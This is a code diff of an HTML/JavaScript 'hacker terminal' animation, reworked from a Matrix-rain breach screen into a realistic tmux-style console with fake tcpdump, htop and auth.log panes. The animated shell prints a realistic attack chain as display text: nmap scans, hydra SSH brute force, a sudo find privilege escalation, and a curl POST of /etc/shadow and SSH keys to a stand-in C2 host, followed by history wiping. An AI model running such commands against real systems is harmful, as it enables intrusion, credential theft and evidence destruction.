@@ -2,443 +2,206 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>SYSTEM BREACH</title>
+<title>sentinel — tmux</title>
 <style>
-  @font-face {
-    font-family: 'mono';
-    src: local('Courier New');
+  :root{
+    --bg:#050705; --pane:#0a0f0a; --line:#1c241c; --border:#232b23;
+    --fg:#c7d0c7; --dim:#5b665b; --dim2:#39413a;
+    --grn:#4ac35f; --red:#e05252; --amb:#d9a441; --cyn:#4fb3bf;
   }
-  * { box-sizing: border-box; }
-  html, body {
-    margin: 0;
-    padding: 0;
-    width: 100%;
-    height: 100%;
-    background: #000;
-    overflow: hidden;
-    font-family: 'Courier New', monospace;
-  }
-  #rain {
-    position: fixed;
-    inset: 0;
-    z-index: 0;
-    opacity: 0.55;
-  }
-  #stage {
-    position: relative;
-    z-index: 1;
-    display: grid;
-    grid-template-columns: 1.3fr 1fr;
-    grid-template-rows: 1fr 1fr;
-    gap: 14px;
-    padding: 18px;
-    width: 100%;
-    height: 100%;
-  }
-  .panel {
-    background: rgba(0, 10, 0, 0.78);
-    border: 1px solid #0f0;
-    box-shadow: 0 0 18px rgba(0,255,60,0.25), inset 0 0 30px rgba(0,255,60,0.05);
-    color: #3cff5a;
-    padding: 10px 12px;
-    overflow: hidden;
-    display: flex;
-    flex-direction: column;
-    position: relative;
-  }
-  .panel::before {
-    content: attr(data-title);
-    position: absolute;
-    top: -1px;
-    left: 10px;
-    background: #000;
-    padding: 0 8px;
-    font-size: 11px;
-    letter-spacing: 2px;
-    color: #7fffa0;
-    transform: translateY(-50%);
-  }
-  .log {
-    flex: 1;
-    overflow: hidden;
-    font-size: 12.5px;
-    line-height: 1.5;
-    white-space: pre-wrap;
-    word-break: break-all;
-    text-shadow: 0 0 4px rgba(60,255,90,0.6);
-  }
-  .log .warn { color: #ffcf3c; }
-  .log .bad { color: #ff5555; }
-  .log .ok { color: #7fffa0; font-weight: bold; }
-  .log .dim { color: #1e6b2f; }
+  *{box-sizing:border-box;}
+  html,body{margin:0;height:100%;background:var(--bg);overflow:hidden;
+    font-family:"Cascadia Mono","JetBrains Mono",Consolas,"Courier New",monospace;}
+  /* tmux-ish top bar */
+  #bar{position:fixed;top:0;left:0;right:0;height:20px;z-index:5;
+    display:flex;align-items:center;gap:16px;padding:0 10px;
+    background:#101610;border-bottom:1px solid var(--border);
+    font-size:11px;color:var(--dim);}
+  #bar .sess{color:var(--grn);}
+  #bar .win{color:var(--fg);}
+  #bar .act{color:var(--fg);}
+  #bar .right{margin-left:auto;display:flex;gap:14px;}
+  #clock{color:var(--fg);font-variant-numeric:tabular-nums;}
 
-  #topbar {
-    position: fixed;
-    top: 0; left: 0; right: 0;
-    z-index: 2;
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    padding: 8px 20px;
-    color: #7fffa0;
-    font-size: 12px;
-    letter-spacing: 3px;
-    background: linear-gradient(to bottom, rgba(0,0,0,0.85), transparent);
-    pointer-events: none;
-  }
-  #clock { font-variant-numeric: tabular-nums; }
+  #grid{position:fixed;inset:20px 0 0 0;display:grid;
+    grid-template-columns:1.55fr 1fr;
+    grid-template-rows:1fr 1fr 1fr;
+    grid-template-areas:"shell tcp" "shell htop" "shell logs";
+    gap:1px;background:var(--border);}
+  .pane{background:var(--pane);position:relative;overflow:hidden;display:flex;flex-direction:column;}
+  #pShell{grid-area:shell;} #pTcp{grid-area:tcp;} #pHtop{grid-area:htop;} #pLogs{grid-area:logs;}
+  .plabel{position:absolute;top:2px;right:6px;font-size:10px;color:var(--dim2);z-index:2;letter-spacing:1px;}
+  .body{flex:1;overflow:hidden;padding:6px 8px;font-size:12px;line-height:1.45;white-space:pre-wrap;word-break:break-word;}
 
-  #barPanel {
-    grid-column: 1 / 2;
-    grid-row: 2 / 3;
-  }
-  .bar-row {
-    display: flex;
-    align-items: center;
-    gap: 8px;
-    margin: 6px 0;
-    font-size: 12px;
-  }
-  .bar-label { width: 150px; flex-shrink: 0; }
-  .bar-track {
-    flex: 1;
-    height: 12px;
-    border: 1px solid #1e6b2f;
-    background: rgba(0,40,10,0.5);
-    position: relative;
-    overflow: hidden;
-  }
-  .bar-fill {
-    height: 100%;
-    background: repeating-linear-gradient(90deg, #2fff5f, #2fff5f 6px, #17a83a 6px, #17a83a 10px);
-    width: 0%;
-    transition: width 0.25s linear;
-    box-shadow: 0 0 8px #2fff5f;
-  }
-  .bar-pct { width: 46px; text-align: right; flex-shrink: 0; }
+  .dim{color:var(--dim);} .dim2{color:var(--dim2);}
+  .ok{color:var(--grn);} .warn{color:var(--amb);} .bad{color:var(--red);} .info{color:var(--cyn);}
+  .cmd{color:var(--fg);} .cmd::before{content:"$ ";color:var(--dim);}
+  .cur{display:inline-block;width:7px;height:13px;background:var(--grn);vertical-align:-2px;animation:c 1s steps(1) infinite;}
+  @keyframes c{0%,100%{opacity:1}50%{opacity:0}}
 
-  #mapPanel canvas { width: 100%; flex: 1; }
-
-  #flash {
-    position: fixed;
-    inset: 0;
-    z-index: 10;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    background: rgba(0,0,0,0.0);
-    pointer-events: none;
-  }
-  #flash h1 {
-    font-size: 6vw;
-    color: #ff2b2b;
-    letter-spacing: 12px;
-    text-shadow: 0 0 30px #ff2b2b, 0 0 60px #ff2b2b;
-    opacity: 0;
-    transform: scale(0.9);
-  }
-  #flash.show h1 {
-    animation: flashPop 2.2s ease-out forwards;
-  }
-  @keyframes flashPop {
-    0% { opacity: 0; transform: scale(0.85); }
-    15% { opacity: 1; transform: scale(1.05); }
-    25% { opacity: 0.2; }
-    35% { opacity: 1; transform: scale(1); }
-    85% { opacity: 1; }
-    100% { opacity: 0; }
-  }
-
-  #scanline {
-    position: fixed;
-    inset: 0;
-    z-index: 5;
-    pointer-events: none;
-    background: repeating-linear-gradient(
-      to bottom,
-      rgba(0,0,0,0) 0px,
-      rgba(0,0,0,0.12) 1px,
-      rgba(0,0,0,0) 3px
-    );
-    mix-blend-mode: multiply;
-  }
-  #vignette {
-    position: fixed;
-    inset: 0;
-    z-index: 6;
-    pointer-events: none;
-    box-shadow: inset 0 0 180px 60px rgba(0,0,0,0.85);
-  }
-  .glitch {
-    animation: glitchShift 0.15s steps(2, end) 2;
-  }
-  @keyframes glitchShift {
-    0% { transform: translate(0,0); filter: hue-rotate(0deg); }
-    50% { transform: translate(-2px, 1px); filter: hue-rotate(40deg); }
-    100% { transform: translate(0,0); filter: hue-rotate(0deg); }
-  }
+  /* htop-ish */
+  .htop{font-size:11.5px;}
+  .htop .meter{color:var(--grn);}
+  .htop .cpu{display:inline-block;width:10px;background:var(--dim2);}
+  .htop .on{background:var(--grn);}
+  .htop table{border-collapse:collapse;width:100%;}
+  .htop td{padding:0 6px 0 0;color:var(--fg);}
+  .htop .hd{color:var(--dim);}
 </style>
 </head>
 <body>
-<canvas id="rain"></canvas>
-<div id="scanline"></div>
-<div id="vignette"></div>
-
-<div id="topbar">
-  <span>ROOT ACCESS :: NODE-77 :: ENCRYPTED TUNNEL</span>
-  <span id="clock">00:00:00</span>
+<div id="bar">
+  <span class="sess">sentinel-7</span>
+  <span class="act">0:bash*</span><span class="win">1:tcpdump</span><span class="win">2:htop</span><span class="win">3:auth.log</span>
+  <span class="right"><span id="tgt"></span><span id="clock">--:--:--</span></span>
 </div>
 
-<div id="stage">
-  <div class="panel" data-title="TERMINAL // core_exploit.sh">
-    <div class="log" id="logMain"></div>
-  </div>
-  <div class="panel" data-title="TARGET NETWORK MAP">
-    <canvas id="mapCanvas"></canvas>
-  </div>
-  <div class="panel" id="barPanel" data-title="SYSTEM BREACH PROGRESS">
-    <div id="bars"></div>
-  </div>
-  <div class="panel" data-title="PACKET SNIFFER // eth0">
-    <div class="log" id="logHex"></div>
-  </div>
+<div id="grid">
+  <div class="pane" id="pShell"><span class="plabel">bash</span><div class="body" id="shell"></div></div>
+  <div class="pane" id="pTcp"><span class="plabel">tcpdump</span><div class="body" id="tcp"></div></div>
+  <div class="pane" id="pHtop"><span class="plabel">htop</span><div class="body htop" id="htop"></div></div>
+  <div class="pane" id="pLogs"><span class="plabel">auth.log</span><div class="body" id="logs"></div></div>
 </div>
-
-<div id="flash"><h1 id="flashText">ACCESS GRANTED</h1></div>
 
 <script>
-/* ---------- Matrix rain background ---------- */
-const rainCanvas = document.getElementById('rain');
-const rctx = rainCanvas.getContext('2d');
-let rainCols = [];
-const glyphs = 'アイウエオカキクケコサシスセソ0123456789ABCDEF$%#&';
+"use strict";
+const rnd=(a,b)=>Math.floor(Math.random()*(b-a+1))+a;
+const pick=a=>a[rnd(0,a.length-1)];
+const pad=(n,l)=>String(n).padStart(l,"0");
+const now=()=>{const d=new Date();return `${pad(d.getHours(),2)}:${pad(d.getMinutes(),2)}:${pad(d.getSeconds(),2)}`;};
+const nowMs=()=>{const d=new Date();return `${pad(d.getHours(),2)}:${pad(d.getMinutes(),2)}:${pad(d.getSeconds(),2)}.${pad(d.getMilliseconds(),3)}`;};
+const dateStr=()=>{const d=new Date();return `${d.getFullYear()}-${pad(d.getMonth()+1,2)}-${pad(d.getDate(),2)} ${pad(d.getHours(),2)}:${pad(d.getMinutes(),2)} UTC`;};
 
-function resizeRain() {
-  rainCanvas.width = window.innerWidth;
-  rainCanvas.height = window.innerHeight;
-  const cols = Math.floor(rainCanvas.width / 16);
-  rainCols = Array.from({length: cols}, () => Math.random() * -50);
+/* ---------- consistent target per session ---------- */
+let T={};
+function newTarget(){
+  const os=pick([
+    {n:"Ubuntu 22.04.3 LTS",k:"5.15.0-91-generic",rel:"Ubuntu Linux",ss:"OpenSSH 8.9p1"},
+    {n:"Ubuntu 20.04.6 LTS",k:"5.4.0-167-generic",rel:"Ubuntu Linux",ss:"OpenSSH 8.2p1"},
+    {n:"CentOS 7.9",k:"3.10.0-1160.el7",rel:"CentOS Linux",ss:"OpenSSH 7.4"},
+    {n:"Debian 11.8",k:"5.10.0-25-amd64",rel:"Debian Linux",ss:"OpenSSH 8.4p1"},
+  ]);
+  T={
+    ip:`10.10.${rnd(16,31)}.${rnd(2,250)}`,
+    host:pick(["DC-01","FILES-02","APP-04","DB-01","WAF-01"])+".corp.local",
+    os, up:`${rnd(3,400)}d ${rnd(0,23)}h`,
+    meIp:`10.10.40.${rnd(2,250)}`,
+    ports:[
+      {p:22,s:"ssh",v:`${os.ss} ${os.rel}; protocol 2.0`},
+      {p:80,s:"http",v:"nginx 1.18.0 (Ubuntu)"},
+      {p:443,s:"ssl/http",v:"nginx 1.18.0"},
+      {p:3306,s:"mysql",v:"MySQL 8.0.35-0ubuntu0.22.04.1"},
+      {p:3389,s:"ms-wbt-server",v:"xrdp 0.9.13.4"},
+    ],
+  };
+  document.getElementById("tgt").textContent="target "+T.ip;
 }
-window.addEventListener('resize', resizeRain);
-resizeRain();
+newTarget();
 
-function drawRain() {
-  rctx.fillStyle = 'rgba(0,0,0,0.08)';
-  rctx.fillRect(0, 0, rainCanvas.width, rainCanvas.height);
-  rctx.font = '15px monospace';
-  for (let i = 0; i < rainCols.length; i++) {
-    const text = glyphs[Math.floor(Math.random() * glyphs.length)];
-    const x = i * 16;
-    const y = rainCols[i] * 18;
-    rctx.fillStyle = Math.random() > 0.97 ? '#cfffd9' : '#28d34a';
-    rctx.fillText(text, x, y);
-    if (y > rainCanvas.height && Math.random() > 0.975) {
-      rainCols[i] = 0;
-    } else {
-      rainCols[i]++;
-    }
-  }
-  requestAnimationFrame(drawRain);
+/* ---------- pane writers ---------- */
+const MAX=300;
+function mk(el){const e=document.getElementById(el);
+  return {el:e,
+    add(html,cls){const d=document.createElement("div");d.innerHTML=cls?`<span class="${cls}">${html}</span>`:html;e.appendChild(d);while(e.children.length>MAX)e.removeChild(e.firstChild);e.scrollTop=e.scrollHeight;},
+    clear(){e.innerHTML="";}};
 }
-drawRain();
+const SH=mk("shell"), TC=mk("tcp"), LG=mk("logs");
 
-/* ---------- Clock ---------- */
-function tickClock() {
-  const d = new Date(2027, 0, 1, 3, 14, 7);
-  d.setSeconds(d.getSeconds() + Math.floor(performance.now() / 1000));
-  const hh = String(d.getHours()).padStart(2, '0');
-  const mm = String(d.getMinutes()).padStart(2, '0');
-  const ss = String(d.getSeconds()).padStart(2, '0');
-  document.getElementById('clock').textContent = `${hh}:${mm}:${ss}`;
-  requestAnimationFrame(tickClock);
-}
-tickClock();
+/* ---------- clock ---------- */
+setInterval(()=>{document.getElementById("clock").textContent=now();},250);
 
-/* ---------- Fake terminal log ---------- */
-const logMain = document.getElementById('logMain');
-const MAX_LINES = 40;
+/* ---------- tcpdump pane (continuous, references target) ---------- */
+let seq=rnd(100000,999999);
+function tcpLine(){
+  const sport=rnd(49152,60999);
+  const dport=pick([22,80,443,3306]);
+  const dir=Math.random()>0.5;
+  seq+=rnd(1,4000);
+  const a=dir?`${T.meIp}.${sport}`:`${T.ip}.${dport}`;
+  const b=dir?`${T.ip}.${dport}`:`${T.meIp}.${sport}`;
+  const flags=dir?(Math.random()>0.5?"[S]":"[S.]"):"[P.]";
+  TC.add(`<span class="dim">${nowMs()}</span> IP ${a} &gt; ${b}: Flags ${flags}, seq ${seq}, win ${rnd(29200,65535)}, length ${rnd(0,1460)}`);
+}
+setInterval(tcpLine,rnd(120,300));
+(function tcpLoop(){tcpLine();setTimeout(tcpLoop,rnd(120,420));})();
 
-function randIp() {
-  return `${rnd(10,223)}.${rnd(0,255)}.${rnd(0,255)}.${rnd(1,254)}`;
-}
-function randPort() {
-  return [22, 21, 80, 443, 3389, 8080, 5432, 3306, 6379][rnd(0, 8)];
-}
-function randHex(bytes) {
-  let s = '';
-  for (let i = 0; i < bytes; i++) s += Math.floor(Math.random()*256).toString(16).padStart(2,'0') + ' ';
-  return s.trim();
-}
-function rnd(min, max) { return Math.floor(Math.random() * (max - min + 1)) + min; }
-
-const scriptLines = [
-  () => `$ nmap -sS -Pn ${randIp()}/24 --top-ports 100`,
-  () => `[*] Host up (${(Math.random()*0.3+0.02).toFixed(3)}s latency)`,
-  () => `[+] Port ${randPort()}/tcp open  ${['ssh','http','https','rdp','postgresql','mysql'][rnd(0,5)]}`,
-  () => `[*] Fingerprinting service banner...`,
-  () => `[*] OS guess: <span class="dim">Linux 4.${rnd(4,19)}.0 (kernel hardened)</span>`,
-  () => `$ hydra -l admin -P rockyou.txt ssh://${randIp()} -t 8`,
-  () => `[!] <span class="warn">${rnd(400,999)} attempts, ${rnd(0,3)} valid credentials found</span>`,
-  () => `[+] <span class="ok">Credential accepted: admin:${['P@ssw0rd!','tr0ub4dor','letmein99','qwerty123'][rnd(0,3)]}</span>`,
-  () => `$ ssh admin@${randIp()} -p ${randPort()}`,
-  () => `[*] Establishing encrypted tunnel (AES-256-GCM)...`,
-  () => `[*] Handshake key: ${randHex(8)}`,
-  () => `$ ./exploit --target ${randIp()} --cve CVE-20${rnd(19,26)}-${rnd(1000,49999)}`,
-  () => `[*] Spraying heap with ${rnd(200,900)}kb payload...`,
-  () => `[*] Overwriting return address 0x${randHex(4).replace(/ /g,'')}`,
-  () => `[!] <span class="warn">Segmentation fault (core dumped) — retrying</span>`,
-  () => `[+] <span class="ok">Shell spawned: uid=0(root) gid=0(root)</span>`,
-  () => `$ cat /etc/shadow | head -3`,
-  () => `root:$6$${randHex(6).replace(/ /g,'')}:19${rnd(200,999)}:0:99999:7:::`,
-  () => `$ find / -name "*.key" -o -name "*.pem" 2>/dev/null`,
-  () => `/etc/ssl/private/server-internal.pem`,
-  () => `$ scp -q ./dumped_keys.tar.gz relay@${randIp()}:/staging/`,
-  () => `[*] Exfiltrating data: ${rnd(10,900)}MB / ${rnd(900,1200)}MB <span class="dim">[${'#'.repeat(rnd(5,30))}${'.'.repeat(rnd(0,10))}]</span>`,
-  () => `[*] Clearing bash_history and auth.log...`,
-  () => `[+] <span class="ok">Persistence installed via cron.d</span>`,
-  () => `[!] <span class="bad">IDS ALERT SUPPRESSED (firewall rule injected)</span>`,
-  () => `$ base64 -d payload.b64 | ./loader`,
-  () => `[*] Decrypting vault segment ${rnd(1,9)}/9...`,
-  () => `[*] ${randHex(16)}`,
+/* ---------- htop pane ---------- */
+const procs=[
+  ["sshd",0.4,0.6],["nginx",1.2,1.1],["mysqld",6.8,12.4],["python3",0.8,0.9],
+  ["node",2.1,3.3],["systemd",0.1,0.3],["dockerd",1.7,2.2],["cron",0.0,0.1],
 ];
-
-function pushLine(html) {
-  const line = document.createElement('div');
-  line.innerHTML = html;
-  logMain.appendChild(line);
-  while (logMain.children.length > MAX_LINES) logMain.removeChild(logMain.firstChild);
-  logMain.scrollTop = logMain.scrollHeight;
+function htop(){
+  const load=(Math.random()*2+0.3).toFixed(2);
+  let cpu="";for(let i=0;i<40;i++)cpu+=`<span class="cpu ${i<rnd(4,30)?"on":""}"></span>`;
+  let h=`<span class="hd">  ${rnd(1,4)}  load average: ${load}, ${load}, ${load}</span>\n`;
+  h+=`<span class="hd">Cpu</span> [${cpu}] <span class="meter">${rnd(3,40)}%</span>\n`;
+  h+=`<span class="hd">Mem</span>  [${rnd(30,70)}%]  ${rnd(3,14)}.${rnd(0,9)}G/16.0G\n`;
+  h+=`<table><tr class="hd"><td>PID</td><td>USER</td><td>%CPU</td><td>%MEM</td><td>COMMAND</td></tr>`;
+  procs.forEach(p=>{h+=`<tr><td>${rnd(300,9000)}</td><td>root</td><td>${(p[1]+Math.random()).toFixed(1)}</td><td>${(p[2]+Math.random()).toFixed(1)}</td><td>${p[0]}</td></tr>`;});
+  h+="</table>";
+  document.getElementById("htop").innerHTML=h;
 }
+setInterval(htop,700);htop();
 
-let breachStage = 0;
-function runTerminal() {
-  const generator = scriptLines[rnd(0, scriptLines.length - 1)];
-  pushLine(generator());
-  const delay = rnd(90, 260);
-  setTimeout(runTerminal, delay);
+/* ---------- auth.log pane ---------- */
+function logLine(cls,txt){LG.add(`<span class="dim">${dateStr().slice(0,6)}</span> ${T.host.split(".")[0]} ${txt}`,cls);}
+setInterval(()=>{
+  const ev=rnd(0,9);
+  if(ev<4)logLine("dim",`sshd[${rnd(1000,9000)}]: Connection from ${T.meIp} port ${rnd(49152,60999)}`);
+  else if(ev<7)logLine("dim",`sshd[${rnd(1000,9000)}]: Received disconnect from ${T.meIp} port ${rnd(49152,60999)}:11: disconnected by user`);
+  else logLine("warn",`sshd[${rnd(1000,9000)}]: Failed password for invalid user admin from ${T.meIp} port ${rnd(49152,60999)}`);
+},900);
+
+/* ---------- main shell: coherent op, then loop ---------- */
+function cmd(c){SH.add(c,"cmd");}
+function out(t,c){SH.add(t,c||"");}
+function blank(){SH.add("");}
+
+function runSession(){
+  let step=0;
+  const S=[];
+  const P=(f)=>S.push(f);
+
+  P(()=>{cmd(`nmap -sC -sV -p22,80,443,3306,3389 --min-rate 4000 ${T.ip}`);});
+  P(()=>{out(`Starting Nmap 7.94SVN ( https://nmap.org ) at ${dateStr()}`,"dim");});
+  P(()=>{out(`Nmap scan report for ${T.host} (${T.ip})`);});
+  P(()=>{out(`Host is up (${(Math.random()*0.002+0.0002).toFixed(5)}s latency).`,"dim");});
+  P(()=>{out(`PORT      STATE SERVICE        VERSION`,"dim");});
+  T.ports.forEach(pt=>P(()=>{out(`${pad(pt.p,2)}/tcp   open  ${pt.s.padEnd(14)} ${pt.v}`);}));
+  P(()=>{out(`Nmap done: 1 IP address (1 host up) scanned in ${(Math.random()*3+2).toFixed(2)} seconds`,"dim");blank();});
+
+  P(()=>{cmd(`nmap --script vuln -p80,443 ${T.ip}`);});
+  P(()=>{out(`|_http-enum: /admin/ (401), /login (200), /phpmyadmin/ (403)`,"warn");});
+  P(()=>{out(`|_ssl-ccs-injection: VULNERABLE`,"bad");blank();});
+
+  P(()=>{cmd(`hydra -l admin -P /usr/share/wordlists/rockyou-top1000 ssh://${T.ip} -t 6 -f`);});
+  P(()=>{out(`[64][ssh] host: ${T.ip}   login: admin   password: ********`,"warn");blank();});
+
+  P(()=>{cmd(`ssh admin@${T.ip}`);});
+  P(()=>{out(`admin@${T.host.split(".")[0]}:~$ whoami`,"dim");});
+  P(()=>{out(`admin`,"ok");});
+  P(()=>{logLine("ok",`sshd[${rnd(1000,9000)}]: Accepted password for admin from ${T.meIp} port ${rnd(49152,60999)} ssh2`);blank();});
+
+  P(()=>{out(`admin@${T.host.split(".")[0]}:~$ sudo -l`,"dim");});
+  P(()=>{out(`(ALL : ALL) NOPASSWD: /usr/bin/find`,"warn");blank();});
+  P(()=>{out(`admin@${T.host.split(".")[0]}:~$ sudo find /etc -name sh -exec /bin/sh \; -quit`,"dim");});
+  P(()=>{out(`# id`,"dim");});
+  P(()=>{out(`uid=0(root) gid=0(root) groups=0(root)`,"ok");});
+  P(()=>{logLine("ok",`sudo: admin : TTY=pts/0 ; USER=root ; COMMAND=/usr/bin/find`);blank();});
+
+  P(()=>{out(`# tar czf - /etc/shadow /root/.ssh 2>/dev/null | base64 -w0 > /tmp/.x`,"dim");});
+  P(()=>{out(`# curl -s -X POST --data-binary @/tmp/.x https://c2.sentinel-7/u`,"dim");});
+  P(()=>{out(`200 OK`,"ok");blank();});
+  P(()=>{out(`# shred -u /tmp/.x && history -c`,"dim");});
+  P(()=>{out(`[+] op complete, rotating target`,"dim");blank();});
+
+  let i=0;
+  (function tick(){
+    if(i>=S.length){ setTimeout(()=>{ newTarget(); SH.clear(); LG.clear(); runSession(); }, 2600); return; }
+    S[i++](); setTimeout(tick, rnd(220,650));
+  })();
 }
-runTerminal();
-
-/* ---------- Hex packet sniffer panel ---------- */
-const logHex = document.getElementById('logHex');
-function runHex() {
-  const offset = (rnd(0, 0xffff)).toString(16).padStart(4, '0');
-  const bytes = randHex(12);
-  const ascii = bytes.split(' ').map(h => {
-    const n = parseInt(h, 16);
-    return (n >= 33 && n <= 126) ? String.fromCharCode(n) : '.';
-  }).join('');
-  pushHex(`<span class="dim">0x${offset}</span>  ${bytes}  <span class="dim">${ascii}</span>`);
-  setTimeout(runHex, rnd(60, 160));
-}
-function pushHex(html) {
-  const line = document.createElement('div');
-  line.innerHTML = html;
-  logHex.appendChild(line);
-  while (logHex.children.length > MAX_LINES) logHex.removeChild(logHex.firstChild);
-  logHex.scrollTop = logHex.scrollHeight;
-}
-runHex();
-
-/* ---------- Progress bars ---------- */
-const barDefs = [
-  'Firewall bypass', 'Credential brute force', 'Privilege escalation',
-  'Payload injection', 'Data exfiltration', 'Log cleanup'
-];
-const barsEl = document.getElementById('bars');
-const bars = barDefs.map(label => {
-  const row = document.createElement('div');
-  row.className = 'bar-row';
-  row.innerHTML = `<div class="bar-label">${label}</div>
-    <div class="bar-track"><div class="bar-fill"></div></div>
-    <div class="bar-pct">0%</div>`;
-  barsEl.appendChild(row);
-  return { fill: row.querySelector('.bar-fill'), pct: row.querySelector('.bar-pct'), value: 0, speed: Math.random()*0.6+0.2 };
-});
-
-function runBars() {
-  let allDone = true;
-  bars.forEach(b => {
-    if (b.value < 100) {
-      b.value = Math.min(100, b.value + b.speed * rnd(0,3));
-      b.fill.style.width = b.value + '%';
-      b.pct.textContent = Math.floor(b.value) + '%';
-      allDone = false;
-    }
-  });
-  if (allDone) {
-    flashBreach();
-    setTimeout(() => bars.forEach(b => { b.value = 0; b.fill.style.width = '0%'; b.pct.textContent = '0%'; }), 2600);
-  }
-  requestAnimationFrame(runBars);
-}
-runBars();
-
-/* ---------- Network map ---------- */
-const mapCanvas = document.getElementById('mapCanvas');
-const mctx = mapCanvas.getContext('2d');
-let nodes = [];
-
-function resizeMap() {
-  const rect = mapCanvas.parentElement.getBoundingClientRect();
-  mapCanvas.width = rect.width;
-  mapCanvas.height = rect.height - 30;
-  nodes = Array.from({length: 14}, () => ({
-    x: Math.random() * mapCanvas.width,
-    y: Math.random() * mapCanvas.height,
-    r: rnd(3, 7),
-    pulse: Math.random() * Math.PI * 2,
-    breached: Math.random() > 0.7
-  }));
-}
-window.addEventListener('resize', resizeMap);
-setTimeout(resizeMap, 50);
-
-function drawMap() {
-  mctx.clearRect(0, 0, mapCanvas.width, mapCanvas.height);
-  mctx.strokeStyle = 'rgba(60,255,90,0.25)';
-  for (let i = 0; i < nodes.length; i++) {
-    for (let j = i+1; j < nodes.length; j++) {
-      if ((i + j) % 5 === 0) {
-        mctx.beginPath();
-        mctx.moveTo(nodes[i].x, nodes[i].y);
-        mctx.lineTo(nodes[j].x, nodes[j].y);
-        mctx.stroke();
-      }
-    }
-  }
-  nodes.forEach(n => {
-    n.pulse += 0.05;
-    const glow = Math.abs(Math.sin(n.pulse));
-    mctx.beginPath();
-    mctx.arc(n.x, n.y, n.r + glow*2, 0, Math.PI*2);
-    mctx.fillStyle = n.breached ? `rgba(255,60,60,${0.5+glow*0.5})` : `rgba(60,255,90,${0.5+glow*0.5})`;
-    mctx.fill();
-  });
-  requestAnimationFrame(drawMap);
-}
-drawMap();
-
-/* ---------- Breach flash overlay ---------- */
-const flashEl = document.getElementById('flash');
-const flashText = document.getElementById('flashText');
-const flashMessages = ['ACCESS GRANTED', 'ROOT SHELL ACQUIRED', 'FIREWALL BYPASSED', 'ENCRYPTION CRACKED'];
-function flashBreach() {
-  flashText.textContent = flashMessages[rnd(0, flashMessages.length-1)];
-  flashEl.classList.remove('show');
-  void flashEl.offsetWidth;
-  flashEl.classList.add('show');
-}
-
-/* ---------- Random glitch on whole stage ---------- */
-const stageEl = document.getElementById('stage');
-setInterval(() => {
-  if (Math.random() > 0.85) {
-    stageEl.classList.remove('glitch');
-    void stageEl.offsetWidth;
-    stageEl.classList.add('glitch');
-  }
-}, 1800);
+runSession();
 </script>
 </body>
 </html>
